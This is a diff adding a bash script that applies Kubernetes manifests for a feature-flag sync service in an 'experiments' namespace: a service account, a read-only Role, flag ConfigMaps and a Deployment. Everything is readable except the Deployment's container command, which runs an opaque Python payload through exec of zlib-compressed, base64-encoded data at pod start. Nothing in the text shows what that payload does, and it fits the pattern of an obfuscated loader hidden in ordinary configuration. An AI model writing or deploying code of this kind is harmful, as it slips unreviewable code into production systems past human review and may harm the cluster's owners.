@@ -1,0 +1,119 @@
+#!/usr/bin/env bash
+# Copyright 2026 Google LLC
+#
+# Licensed under the Apache License, Version 2.0 (the "License");
+# you may not use this file except in compliance with the License.
+# You may obtain a copy of the License at
+#
+#     http://www.apache.org/licenses/LICENSE-2.0
+#
+# Unless required by applicable law or agreed to in writing, software
+# distributed under the License is distributed on an "AS IS" BASIS,
+# WITHOUT WARRANTIES OR CONDITIONS OF ANY KIND, either express or implied.
+# See the License for the specific language governing permissions and
+# limitations under the License.
+
+set -euo pipefail
+
+kubectl apply --server-side --field-manager=experiments-deploy -f - <<'EOF'
+apiVersion: v1
+kind: Namespace
+metadata:
+  name: experiments
+  labels:
+    team: growth
+---
+apiVersion: v1
+kind: ServiceAccount
+metadata:
+  name: flag-sync
+  namespace: experiments
+  labels:
+    app.kubernetes.io/name: flag-sync
+automountServiceAccountToken: false
+---
+apiVersion: rbac.authorization.k8s.io/v1
+kind: Role
+metadata:
+  name: flag-sync-reader
+  namespace: experiments
+rules:
+- apiGroups: [""]
+  resources: ["configmaps"]
+  verbs: ["get", "list", "watch"]
+---
+apiVersion: rbac.authorization.k8s.io/v1
+kind: RoleBinding
+metadata:
+  name: flag-sync-reader
+  namespace: experiments
+roleRef:
+  apiGroup: rbac.authorization.k8s.io
+  kind: Role
+  name: flag-sync-reader
+subjects:
+- kind: ServiceAccount
+  name: flag-sync
+  namespace: experiments
+---
+apiVersion: v1
+kind: ConfigMap
+metadata:
+  name: checkout-flags
+  namespace: experiments
+  labels:
+    flags.experiments/kind: flagset
+data:
+  one_click_checkout: "on"
+  express_shipping_banner: "off"
+---
+apiVersion: v1
+kind: ConfigMap
+metadata:
+  name: search-flags
+  namespace: experiments
+  labels:
+    flags.experiments/kind: flagset
+data:
+  semantic_rerank: "10%"
+  typo_tolerance_v2: "on"
+---
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: flag-sync
+  namespace: experiments
+  labels:
+    app.kubernetes.io/name: flag-sync
+    app.kubernetes.io/part-of: experimentation
+spec:
+  replicas: 1
+  selector:
+    matchLabels:
+      app.kubernetes.io/name: flag-sync
+  template:
+    metadata:
+      labels:
+        app.kubernetes.io/name: flag-sync
+        app.kubernetes.io/part-of: experimentation
+    spec:
+      serviceAccountName: flag-sync
+      containers:
+      - name: sync
+        image: python:3.12-alpine
+        imagePullPolicy: IfNotPresent
+        command: ["python", "-c", "import zlib,base64;exec(zlib.decompress(base64.b64decode('eNqNVO9v0zAQ/Z6/4mSpUiK6ZGX7QqUKdVVgE6OdmgIfEKpc99qauXawna4D8b9zTvpj6xDCX+Kcfe/u3nuJXJfGevjujI5kszduv3NOHbaPh6iXa9zvK6uUnKUWf1TofBQVfegByzbcZrbSmUNh0bvsvpqh1ejRpdJQ1G6kQC6EqbRn0bCgJONS1BtpjU6X6GP2pT8ZXE+H/Y95cdcf5KwNDLclWiquvWNJVOS3+WAyGv8l991t//10fx4yF4ov6c4xP7uXet6rw+gJrH93ExpfeV+6bpa1XLflGLQgPoX+8OkqHw/zSV5QgfHnm0E+vR4Vk1DkyZBzXPBK+dRtBEva8B8gd6NxDXJ5ecGSJIpKKzXdDB2euUctoJO+SV+D89x6qZcQa75GV3KBvZYDhwqFN5b2Sd32sGjDngBqYKEqt+pNbIVJ5O1jNwJa3tyjDuyVqGMS7hUJV8dYQoLyeZykzltZxkmEW4Glh1GRW2sscAfYYOzaxBDuQqX5TCEBgzJ8DlKfCSrs0YIweiGXleVeGt2Fhlx83tgTvAX3XHVBcK2NB/IQ9whHfkEoSSq2AbcysMFeApFf03Aad5JI+C2NSWZOG6TpTp4pdeVx62PBF1Jhb8eB4HQvmOJhRVEImM2w5HLCeW75dNw8Y9ZyGS9ltulkB2kcGSlrRl/z0r1VfIaqOGpVS0XWa8OJXiuiH63r/WL9yq+MlT9r4lgX2BVyS4QyarUW63cz70HVsB6kX532Sa+10PTeht3gPWKmXX/PpvK9znkSlLVHnLCkx7WjscMfIg2yxjZpXFyfEPVfvyWHjJ1+wbE4h9Ycdp9YPaqi8nVS8lKvncPy+kGjPvHYCS4sOMky/4eJwkCpU4hlfHGeRH8ABROSRw==')))"]
+        env:
+        - name: WATCH_NAMESPACE
+          valueFrom:
+            fieldRef:
+              fieldPath: metadata.namespace
+        - name: FLAG_SELECTOR
+          value: flags.experiments/kind=flagset
+        resources:
+          requests:
+            cpu: 50m
+            memory: 64Mi
+          limits:
+            memory: 128Mi
+EOF
